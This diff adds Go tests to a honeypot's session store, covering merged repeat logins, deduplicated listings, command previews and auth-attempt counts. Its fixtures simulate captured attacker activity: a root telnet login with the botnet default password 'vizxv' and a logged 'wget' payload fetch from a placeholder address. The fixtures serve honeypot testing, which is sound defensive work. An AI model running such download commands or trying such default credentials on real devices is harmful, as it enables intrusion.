@@ -213,3 +213,126 @@ func TestListSessionAuthUsesIndexes(t *testing.T) {
 		t.Fatalf("iterate plan: %v", err)
 	}
 }
+
+// openTestStore opens an in-memory store closed at the end of the test.
+func openTestStore(t *testing.T) *Store {
+	t.Helper()
+	st, err := Open(t.Context(), "")
+	if err != nil {
+		t.Fatalf("open store: %v", err)
+	}
+	t.Cleanup(func() {
+		if err := st.Close(); err != nil {
+			t.Errorf("close store: %v", err)
+		}
+	})
+	return st
+}
+
+// repeatLogin is the nth identical login by one bot, a second after the last.
+func repeatLogin(base time.Time, n int) *ingest.SessionBundle {
+	start := base.Add(time.Duration(n) * time.Second)
+	return &ingest.SessionBundle{
+		Sensor: "s1", SID: "repeat-" + strconv.Itoa(n), Env: "dragonflybsd", Hostname: "dfly-01",
+		OS: "DragonFly BSD", Arch: "x86_64", User: "root", AuthMethod: "telnet", Password: "vizxv",
+		RemoteIP: "203.0.113.77", StartTime: start, EndTime: start.Add(time.Second),
+		Events: []ingest.Event{{TS: start, Kind: "cmd", Input: "wget http://198.51.100.7/x"}},
+	}
+}
+
+func TestSupersessionStopsGrowingAtLimit(t *testing.T) {
+	ctx := t.Context()
+	st := openTestStore(t)
+	base := time.Now().UTC().Truncate(time.Second).Add(-time.Hour)
+
+	logins := make(map[string]int)
+	for n := range maxMergedLogins + 5 {
+		id, _, err := st.IngestSession(ctx, repeatLogin(base, n))
+		if err != nil {
+			t.Fatalf("ingest login %d: %v", n, err)
+		}
+		logins[id]++
+	}
+	if len(logins) != 2 || logins[MakeSessionID("s1", "repeat-0")] != maxMergedLogins {
+		t.Errorf("logins per session = %v, want %d in the first and 5 in a second", logins, maxMergedLogins)
+	}
+
+	// The two halves are the same interaction, so listings still show one row,
+	// including when the search matches both.
+	for _, query := range []string{"", "wget"} {
+		list, err := st.ListSessions(ctx, &SessionFilter{Query: query, Dedupe: true})
+		if err != nil {
+			t.Fatalf("ListSessions(%q): %v", query, err)
+		}
+		total := 0
+		for _, sess := range list {
+			total += sess.Repeats
+		}
+		if total != 2 {
+			t.Errorf("ListSessions(%q) = %d rows covering %d sessions, want 2 sessions", query, len(list), total)
+		}
+	}
+	if list, err := st.ListSessions(ctx, &SessionFilter{Query: "nosuchcommand", Dedupe: true}); err != nil || len(list) != 0 {
+		t.Errorf("ListSessions(no match) = %d rows, err %v; want none", len(list), err)
+	}
+}
+
+func TestSessionPreviewsReturnLatestInputsInOrder(t *testing.T) {
+	ctx := t.Context()
+	st := openTestStore(t)
+	base := time.Now().UTC().Truncate(time.Second).Add(-time.Hour)
+	bundle := repeatLogin(base, 0)
+	bundle.Events = nil
+	for i := range 6 {
+		bundle.Events = append(bundle.Events, ingest.Event{TS: base.Add(time.Duration(i) * time.Second), Kind: "cmd", Input: "step " + strconv.Itoa(i)})
+	}
+	id, _, err := st.IngestSession(ctx, bundle)
+	if err != nil {
+		t.Fatalf("ingest: %v", err)
+	}
+	previews, err := st.SessionPreviews(ctx, []string{id, "missing"}, 3)
+	if err != nil {
+		t.Fatalf("SessionPreviews: %v", err)
+	}
+	var got []string
+	for _, ev := range previews[id] {
+		got = append(got, ev.Input)
+	}
+	if want := "step 3,step 4,step 5"; strings.Join(got, ",") != want {
+		t.Errorf("previews = %v, want %s", got, want)
+	}
+}
+
+func TestHoneypotAuthCountsIncludeNewAttempts(t *testing.T) {
+	ctx := t.Context()
+	st := openTestStore(t)
+	base := time.Now().UTC().Truncate(time.Second).Add(-time.Hour)
+	if _, _, err := st.IngestSession(ctx, repeatLogin(base, 0)); err != nil {
+		t.Fatalf("ingest: %v", err)
+	}
+	count := func() int64 {
+		t.Helper()
+		hosts, err := st.ListHoneypots(ctx)
+		if err != nil || len(hosts) != 1 {
+			t.Fatalf("ListHoneypots = %d hosts, err %v; want 1", len(hosts), err)
+		}
+		return hosts[0].TotalAuthAttempts
+	}
+	if got := count(); got != 1 {
+		t.Fatalf("auth attempts = %d, want 1", got)
+	}
+	batch := &ingest.AuthBatch{Sensor: "s1", Hostname: "dfly-01", OS: "DragonFly BSD"}
+	for i := range 3 {
+		batch.Attempts = append(batch.Attempts, ingest.AuthAttempt{
+			LocalID: int64(i + 1), TS: base, RemoteIP: "203.0.113.78", User: "root", Method: "password", Secret: "guess",
+		})
+	}
+	if _, err := st.IngestAuthBatch(ctx, batch); err != nil {
+		t.Fatalf("ingest auth: %v", err)
+	}
+	for range 2 { // the second call has nothing new to count
+		if got := count(); got != 4 {
+			t.Errorf("auth attempts = %d, want 4", got)
+		}
+	}
+}
